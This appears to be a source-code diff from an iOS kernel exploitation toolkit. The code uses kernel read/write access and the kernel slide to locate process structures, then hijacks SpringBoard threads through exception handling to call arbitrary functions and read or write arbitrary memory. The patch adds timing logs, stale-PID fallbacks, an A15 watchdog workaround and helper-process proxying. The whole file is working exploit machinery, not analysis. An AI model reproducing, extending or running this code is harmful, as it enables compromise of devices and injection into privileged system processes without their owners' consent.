+        memset(&gRCDuoDispatchTotals, 0, sizeof(gRCDuoDispatchTotals));
         switch (kind) {
             case RCDuoGeneralCommandCallName: {
                 uint64_t function = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
@@ -10747,6 +11021,25 @@ static BOOL RCDuoGeneralSessionLoop(
                 commandError = RCError(188,
                     @"general-session received an unknown command");
                 break;
+        }
+
+        if (timing) {
+            static const char *const kinds[] = {
+                "none", "call-name", "call-address", "read", "write",
+            };
+            const unsigned k = (unsigned)kind;
+            const RCDuoDispatchTotals t = gRCDuoDispatchTotals;
+            /* prepare = A13 thread-options read/write and carrier drain;
+             * wait = SpringBoard running the call and the trap coming back. */
+            RCLog(logger,
+                @"RC DUO GENERAL_CMD kind=%s name=%s bytes=%zu ok=%d dispatches=%u total_ms=%.1f dispatch_ms=%.1f translate_ms=%.1f prepare_ms=%.1f reply_ms=%.1f wait_ms=%.1f",
+                k < sizeof(kinds) / sizeof(kinds[0]) ? kinds[k] : "?",
+                kind == RCDuoGeneralCommandCallName ? name : "-",
+                (kind == RCDuoGeneralCommandRead ||
+                 kind == RCDuoGeneralCommandWrite) ? size : (size_t)0,
+                ok, t.calls,
+                (CFAbsoluteTimeGetCurrent() - commandStart) * 1000.0,
+                t.totalMs, t.translateMs, t.prepareMs, t.replyMs, t.waitMs);
         }
 
         pthread_mutex_lock(&gRCDuoGeneral.mutex);
@@ -10854,18 +11147,79 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
     if (runOverlay && progress) progress(0);
     pid_t springBoardPID = RCTargetPIDFromArguments();
+    const BOOL springBoardPIDHinted = RCTargetPIDWasHinted();
     if (!RCReadSessionBegin(&operationError,
                             @"remote-call discovery")) goto cleanup;
     readSessionOpen = YES;
-    if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
-                            &operationError)) goto cleanup;
-    if (springBoardPID > 1) {
-        if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
-                                &targetProc, &operationError)) goto cleanup;
-    } else if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
-                                    &targetProc, &springBoardPID,
-                                    &operationError)) {
+    const pid_t selfPID = getpid();
+    BOOL pairResolved = NO;
+    if (springBoardPID > 1 && o->pid_hash_descriptor == 0) {
+        // A13 has no PID hash descriptor. Resolve self+target in one allproc
+        // walk instead of two (22s + 59s in the measured run).
+        if (RCResolveProcPairByPID(selfPID, springBoardPID, info.kernelSlide,
+                                   &selfProc, &targetProc,
+                                   &operationError)) {
+            pairResolved = YES;
+        } else if (springBoardPIDHinted) {
+            // The cached/default hint is stale; fall back to the name walk.
+            operationError = nil;
+            springBoardPID = -1;
+        } else {
+            goto cleanup;
+        }
+    } else if (!RCResolveProcByPID(selfPID, info.kernelSlide, &selfProc,
+                                   &operationError)) {
         goto cleanup;
+    }
+    if (springBoardPID > 1) {
+        if (!pairResolved &&
+            !RCResolveProcByPID(springBoardPID, info.kernelSlide,
+                                &targetProc, &operationError)) {
+            if (!springBoardPIDHinted) goto cleanup;
+            operationError = nil;
+            springBoardPID = -1;
+        }
+        if (springBoardPID > 1 && springBoardPIDHinted) {
+            char hintName[17] = {0};
+            NSError *hintNameError = nil;
+            BOOL hintNameOK =
+                RCRead(targetProc + o->proc_name, hintName,
+                       sizeof(hintName) - 1, &hintNameError,
+                       @"SpringBoard PID hint proc name") &&
+                strcmp(hintName, "SpringBoard") == 0;
+            if (!hintNameOK) {
+                RCLog(gRCProcFindLogger,
+                      @"RC DUO PROC-FIND hint pid=%d was not SpringBoard — falling back to name walk",
+                      (int)springBoardPID);
+                springBoardPID = -1;
+                operationError = nil;
+                if (!selfProc &&
+                    !RCResolveProcByPID(selfPID, info.kernelSlide,
+                                        &selfProc, &operationError)) {
+                    goto cleanup;
+                }
+                if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
+                                         selfProc, &targetProc,
+                                         &springBoardPID, &operationError)) {
+                    goto cleanup;
+                }
+            }
+        }
+    }
+    if (springBoardPID <= 1) {
+        // A stale PID hint can fail the pair/target lookup and clear
+        // springBoardPID; make sure selfProc is resolved before the name walk.
+        if (!selfProc &&
+            !RCResolveProcByPID(selfPID, info.kernelSlide,
+                                &selfProc, &operationError)) {
+            goto cleanup;
+        }
+        if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
+                                 selfProc,
+                                 &targetProc, &springBoardPID,
+                                 &operationError)) {
+            goto cleanup;
+        }
     }
     RCDeriveProcTaskOffset(selfProc);
     RCDeriveProcTaskOffset(targetProc);
@@ -11324,6 +11678,21 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             firstException.state.flags]);
         goto cleanup;
     }
+    if (KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24A446H18Phone14 && !readSessionOpen) {
+        /* Terminus PR #22: the A15's exact 64-bit option write loads a fresh
+         * maxq model and leaves it resident for the 1.5 s visibility timeout.
+         * With the read session open, every exception-reply options write
+         * takes the observed (readback-verified) route with immediate
+         * unload, which keeps the run inside SpringBoard's watchdog window.
+         * The target is already parked in the exception here. */
+        if (!RCReadSessionBegin(&operationError,
+                                @"remote-call A15 reply writes")) {
+            goto cleanup;
+        }
+        readSessionOpen = YES;
+        RCLog(logger, @"RC DUO BULK_SESSION opened=1 purpose=a15-reply-writes");
+    }
 
     RCDuoThreadState callState = firstException.state;
     uint64_t signedPC = 0, signedLR = 0;
@@ -11598,8 +11967,10 @@ cleanup:
     // retain the live receive right until reboot instead.
     if (actionsMayBeInstalled) {
         gRCDuoCleanupRequiresReboot = YES;
+        gRCDuoCleanupRebootTargetPID = springBoardPID;
         RCLog(logger,
-              @"RC DUO CLEANUP target_handler_retained=1 reason=threads-ro-rotated reboot_required=1");
+              @"RC DUO CLEANUP target_handler_retained=1 reason=threads-ro-rotated reboot_required=1 pid=%d",
+              springBoardPID);
     }
     if (!success && firstExceptionReceived && !firstExceptionReplied) {
         NSError *replyError = nil;
@@ -11810,6 +12181,9 @@ void krw_duo_general_session_stop(void) {
 }
 
 BOOL krw_duo_general_session_active(void) {
+    // Persistent helper owns the target session; the app only holds a proxy.
+    if (terminus_backend_is_helper_client())
+        return terminus_backend_helper_duo_active();
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
     BOOL active = gRCDuoGeneral.threadStarted &&
@@ -11820,6 +12194,11 @@ BOOL krw_duo_general_session_active(void) {
 }
 
 pid_t krw_duo_general_session_pid(void) {
+    if (terminus_backend_is_helper_client()) {
+        pid_t pid = 0;
+        terminus_backend_helper_duo_pid(&pid);
+        return pid;
+    }
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
     pid_t pid = gRCDuoGeneral.targetPID;
@@ -11828,6 +12207,11 @@ pid_t krw_duo_general_session_pid(void) {
 }
 
 uint64_t krw_duo_general_session_generation(void) {
+    if (terminus_backend_is_helper_client()) {
+        uint64_t generation = 0;
+        terminus_backend_helper_duo_generation(&generation);
+        return generation;
+    }
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
     uint64_t generation = gRCDuoGeneral.generation;
@@ -11894,12 +12278,34 @@ BOOL krw_duo_general_call_name(const char *name, const uint64_t *args,
             @"Duo general call name was empty");
         return NO;
     }
+    if (terminus_backend_is_helper_client()) {
+        uint64_t helperResult = 0;
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_call_name(name, args,
+                                                        &helperResult,
+                                                        &helperError);
+        if (result) *result = helperResult;
+        if (!ok && error)
+            *error = RCError(196, helperError ?: @"Duo general call failed");
+        return ok;
+    }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandCallName, name, 0, args, 0,
                               NULL, 0, result, error);
 }
 
 BOOL krw_duo_general_call_address(uint64_t address, const uint64_t *args,
                                   uint64_t *result, NSError **error) {
+    if (terminus_backend_is_helper_client()) {
+        uint64_t helperResult = 0;
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_call_address(address, args,
+                                                           &helperResult,
+                                                           &helperError);
+        if (result) *result = helperResult;
+        if (!ok && error)
+            *error = RCError(196, helperError ?: @"Duo general call failed");
+        return ok;
+    }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandCallAddress, NULL, address,
                               args, 0, NULL, 0, result, error);
 }
@@ -11911,6 +12317,14 @@ BOOL krw_duo_general_read(uint64_t address, void *buffer, size_t size,
             @"Duo general read buffer was NULL");
         return NO;
     }
+    if (terminus_backend_is_helper_client()) {
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_read(address, buffer, size,
+                                                   &helperError);
+        if (!ok && error)
+            *error = RCError(197, helperError ?: @"Duo general read failed");
+        return ok;
+    }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandRead, NULL, 0, NULL, address,
                               buffer, size, NULL, error);
 }
@@ -11921,6 +12335,14 @@ BOOL krw_duo_general_write(uint64_t address, const void *buffer, size_t size,
         if (error) *error = RCError(198,
             @"Duo general write buffer was NULL");
         return NO;
+    }
+    if (terminus_backend_is_helper_client()) {
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_write(address, buffer, size,
+                                                    &helperError);
+        if (!ok && error)
+            *error = RCError(198, helperError ?: @"Duo general write failed");
+        return ok;
     }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandWrite, NULL, 0, NULL, address,
                               (void *)buffer, size, NULL, error);
